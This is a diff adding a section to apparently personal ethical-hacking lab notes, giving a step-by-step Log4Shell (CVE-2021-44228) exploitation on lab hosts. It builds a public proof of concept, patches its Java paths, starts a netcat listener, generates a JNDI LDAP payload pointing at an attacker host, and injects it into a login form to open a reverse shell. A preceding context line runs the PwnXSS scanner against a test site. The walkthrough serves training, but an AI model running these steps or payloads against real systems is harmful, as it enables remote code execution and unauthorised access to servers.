@@ -552,6 +552,59 @@ cd /home/attacker/PwnXSS
 python3 pwnxss.py -u http://testphp.vulnweb.com
 ```
 
+### Gain Access by Exploiting Log4j Vulnerability (CVE-2021-44228)
+
+Run under Ubuntu:
+```bash
+sudo apt-get update
+sudo apt-get install docker.io
+
+cd /home/ubuntu/log4j-shell-poc/
+docker build -t log4j-shell-poc .
+docker run --network host log4j-shell-poc
+```
+
+Run under Parrot Security:
+
+- Visit http://10.10.1.9:8080
+
+- Run in terminal 1:
+```bash
+cd /home/attacker/log4j-shell-poc
+```
+
+- Run in termical 2 with root permission:
+```bash
+cd /home/attacker
+tar -xf jdk-8u202-linux-x64.tar.gz
+mv jdk1.8.0_202 /usr/bin/
+```
+
+- Go back to Terminal 1 and edit `poc.py`.
+  - Edit line 62
+    - Replace `jdk1.8.0_20/bin/javac` with `/usr/bin/jdk1.8.0_202/bin/javac`.
+  - Edit line 87
+    - Replace `jdk1.8.0_20/bin/java` with `/usr/bin/jdk1.8.0_202/bin/java`.
+  - Edit line 99
+    - Replace `jdk1.8.0_20/bin/java` with `/usr/bin/jdk1.8.0_202/bin/java`.
+
+- Run in terminal 3 and initiate a netcat listener.
+```bash
+nc -lvp 9001
+```
+
+- Run in terminal 1:
+```bash
+python3 poc.py --userip 10.10.1.13 --webport 8000 --lport 9001
+```
+- Copy the payload generated in the send me section.
+  - `Send me: ${jndi:ldap://10.10.1.13:1389/a}`
+
+- Visit http://10.10.1.9:8080
+  - Copy `${jndi:ldap://10.10.1.13:1389/a}` to username field and type `password` in password field.
+- Sitch to the netcat (terminal 3) listener, you can see that a reverse shell is opened.
+  - Use `pwd` and `whoami` and check if the reverse shell works.
+
 ## Windows
 
 | Command | Description |
